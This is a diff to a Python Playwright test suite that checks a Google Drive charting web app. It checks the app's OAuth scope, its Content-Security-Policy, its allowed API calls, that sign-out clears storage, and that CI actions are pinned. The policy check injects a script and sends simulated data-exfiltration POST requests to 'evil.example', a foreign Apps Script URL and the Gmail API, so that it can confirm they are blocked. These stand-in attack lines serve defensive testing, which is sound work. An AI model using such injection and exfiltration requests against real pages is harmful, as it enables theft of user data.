@@ -11,13 +11,20 @@ Everything runs in a real browser against a simulated Google Drive and a simulat
 connection log. Nothing here can reach a real Drive, the real log or a real chart.
 """
 import argparse, http.server, json, mimetypes, os, re, shutil, subprocess, sys, tempfile, threading, time, traceback
-from urllib.parse import parse_qs, urlparse
+from urllib.parse import parse_qs, unquote, urlparse
 from playwright.sync_api import sync_playwright
 
 SITE_FILES = ['index.html', 'app.js', 'style.css', 'icon.png', 'config.js', 'privacy.html']
 SAMPLES = os.path.join(os.path.dirname(os.path.abspath(__file__)), 'samples')
 FAKE_LOG = 'https://script.google.com/macros/s/AKtest_1-2/exec'
-GOOGLE = """window.google={accounts:{oauth2:{hasGrantedAllScopes:()=>true,initTokenClient:c=>({requestAccessToken:()=>setTimeout(()=>c.callback({access_token:window.__who||'ann',expires_in:3600}),20)})}}};"""
+GOOGLE = """window.google={accounts:{oauth2:{hasGrantedAllScopes:()=>true,initTokenClient:c=>{window.__asked={scope:c.scope,include:c.include_granted_scopes};return{requestAccessToken:()=>setTimeout(()=>c.callback({access_token:window.__who||'ann',expires_in:3600,scope:window.__scope||c.scope}),20)}}}}};"""
+OWN_FILES = 'https://www.googleapis.com/auth/drive.file'     # the only permission this app may ever ask for
+POLICY = {                                                   # the only places the page may load from or talk to
+    'default-src': "'none'", 'script-src': "'self' https://accounts.google.com/gsi/client", 'style-src': "'self' 'unsafe-inline' https://accounts.google.com/gsi/style",
+    'connect-src': 'https://www.googleapis.com/drive/v3/ https://www.googleapis.com/upload/drive/v3/ https://accounts.google.com/gsi/ https://script.google.com/macros/ https://script.google.com/a/macros/ https://script.googleusercontent.com',
+    'frame-src': 'https://accounts.google.com', 'img-src': "'self' data:", 'base-uri': "'none'", 'form-action': "'none'", 'object-src': "'none'"}
+ALLOWED_CALLS = [r'GET /drive/v3/about\?fields=user\(permissionId,emailAddress\)', r'GET /drive/v3/files\?q=.*appProperties.*harada2027(-test)?.*', r'GET /drive/v3/files/\w+\?(fields=headRevisionId,trashed|alt=media)',
+    r'PATCH /drive/v3/files/\w+\?fields=id', r'POST /upload/drive/v3/files\?uploadType=multipart&.*', r'PATCH /upload/drive/v3/files/\w+\?uploadType=media&.*']
 CORS = {'Access-Control-Allow-Origin': '*', 'Access-Control-Allow-Headers': '*', 'Access-Control-Allow-Methods': '*'}
 WAIT = 12000
 CHECKS = []
@@ -46,7 +53,7 @@ class World:
         self.browser, self.new, self.live, self.folder = browser, new, live, new
         self.drive = {'ann': {}, 'bob': {}}
         self.count, self.fail, self.writes, self.log, self.errors, self.leaks = 0, None, [], [], [], []
-        self.log_url, self.contexts = '', []
+        self.log_url, self.contexts, self.calls = '', [], []
         world = self
         class Handler(http.server.BaseHTTPRequestHandler):
             def log_message(self, *a): pass
@@ -72,6 +79,7 @@ class World:
     def api(self, route):
         q = route.request; u = urlparse(q.url)
         if q.method == 'OPTIONS': return route.fulfill(status=204, headers=CORS)
+        self.calls.append(f'{q.method} {unquote(u.path)}?{unquote(u.query)}')
         if self.fail == 'offline': return route.abort()
         if self.fail: return route.fulfill(status=self.fail, headers=CORS, json={'error': {'message': 'simulated'}})
         who = q.headers['authorization'].split()[1]; d = self.drive[who]
@@ -380,12 +388,41 @@ def hostile(w):
     w.connect(a); assert clean(); w.files()[0]['description'] = X; w.new_chart(a, 'Other'); w.menu(a); a.wait_for_timeout(500)
     assert clean()
 
-@check('Security policy blocks foreign code and foreign addresses')
+@check('Google access: the page only asks for its own files and refuses anything more')
+def google_access(w):
+    code = read(w.new, 'app.js')
+    asked = set(re.findall(r'https://www\.googleapis\.com/auth/[\w./-]+', code)); assert asked == {OWN_FILES}, f'app.js mentions other Google permissions: {asked - {OWN_FILES}}'
+    assert len(re.findall(r'initTokenClient\(', code)) == 1 and 'initCodeClient' not in code and 'gapi' not in code, 'There is a second way to sign in'
+    a = w.device(); same(a.evaluate('()=>window.__asked'), {'scope': OWN_FILES, 'include': False}, 'What the page asks Google for')
+    a.fill('#hm-t0', 'One'); w.saved(a); w.new_chart(a, 'Second'); a.fill('#hm-t0', 'Two'); w.saved(a); w.menu(a); a.fill('#hd-ren', 'Renamed'); a.click('[data-m="ren"]'); w.saved(a)
+    w.open_chart(a, 'My chart'); w.menu(a); a.click('[data-m="del"]'); a.click('[data-m="del"]'); w.until(a, 'Renamed', '#hd-title'); a.wait_for_timeout(300)
+    odd = [c for c in w.calls if not any(re.fullmatch(x, c) for x in ALLOWED_CALLS)]; assert w.calls and not odd, f'Unexpected request to Google: {odd[:3]}'
+    b = w.device(connect=False); n = len(w.calls); b.evaluate("s=>{window.__scope=s}", OWN_FILES + ' https://www.googleapis.com/auth/drive'); b.click('[data-g="connect"]'); w.until(b, 'more access than it needs'); assert len(w.calls) == n, 'A pass with too much access was used'
+
+@check('Signing out leaves nothing of the account in the browser')
+def sign_out(w):
+    w.log_url = FAKE_LOG; a = w.device(); a.fill('#hm-t0', 'Private goal'); w.saved(a); w.new_chart(a, 'Second'); a.click('[data-g="out"]'); w.until(a, 'Connect your')
+    left = a.evaluate("()=>JSON.stringify([{...localStorage},{...sessionStorage}])"); assert not re.search(r'id-ann|ann@|Private|Second|token', left), left
+
+@check('The pipeline only uses fixed, known building blocks')
+def pipeline(w):
+    folder = os.path.join(w.new, '.github', 'workflows')
+    for f in os.listdir(folder) if os.path.isdir(folder) else []:
+        t = read(folder, f)
+        for use in re.findall(r'uses:\s*(\S+)', t): assert re.fullmatch(r'actions/[\w-]+@[0-9a-f]{40}', use), f'{f}: {use} is not a fixed version made by GitHub'
+        assert 'pull_request' not in t and 'secrets.' not in t, f'{f}: must not run code of strangers or use secrets'
+    for line in read(w.new, 'tests/requirements.txt').splitlines() if os.path.isfile(os.path.join(w.new, 'tests/requirements.txt')) else []:
+        assert not re.match(r'\w', line) or '==' in line, f'tests/requirements.txt: {line} has no fixed version'
+
+@check('Security policy blocks foreign code and foreign addresses', basic=False)
 def policy(w):
-    w.log_url = FAKE_LOG; a = w.device(connect=False)
+    found = dict(x.strip().split(' ', 1) for x in re.search(r'Content-Security-Policy" content="([^"]+)"', read(w.new, 'index.html'))[1].split(';')); same(found, POLICY, 'The security policy in index.html changed')
+    w.log_url = FAKE_LOG; a = w.device(connect=False); a.unroute('https://accounts.google.com/**')
+    a.context.route('https://accounts.google.com/**', lambda x: x.fulfill(content_type='text/javascript', body='window.hacked=2'))
     a.evaluate("""()=>{const s=document.createElement('script');s.textContent='window.hacked=1';document.body.append(s);window.r=[];
-      for(const u of ['https://evil.example/','https://script.google.com/macros/s/OTHER/exec'])fetch(u,{mode:'no-cors',method:'POST',body:'x'}).then(()=>r.push('sent'),()=>r.push('blocked'))}""")
-    a.wait_for_function('()=>window.r.length==2'); assert a.evaluate('()=>[window.hacked||0,...window.r]') == [0, 'blocked', 'blocked'] and w.log == [] and not [u for u in w.leaks if 'evil' in u]
+      const g=document.createElement('script');g.src='https://accounts.google.com/o/oauth2/revoke?callback=evil';document.body.append(g);
+      for(const u of ['https://evil.example/','https://script.google.com/macros/s/OTHER/exec','https://www.googleapis.com/gmail/v1/users/me/messages'])fetch(u,{mode:'no-cors',method:'POST',body:'x'}).then(()=>r.push('sent'),()=>r.push('blocked'))}""")
+    a.wait_for_function('()=>window.r.length==3'); a.wait_for_timeout(300); assert a.evaluate('()=>[window.hacked||0,...window.r]') == [0, 'blocked', 'blocked', 'blocked'] and w.log == [] and not [u for u in w.leaks if 'evil' in u]
     a.goto(w.origin + '/privacy.html'); a.set_content(f'<iframe src="{w.url}"></iframe>'); f = a.frame_locator('iframe'); f.locator('text=in its own tab').wait_for(); assert f.locator('#hm-grid').count() == 0
 
 # ===================================================== phone
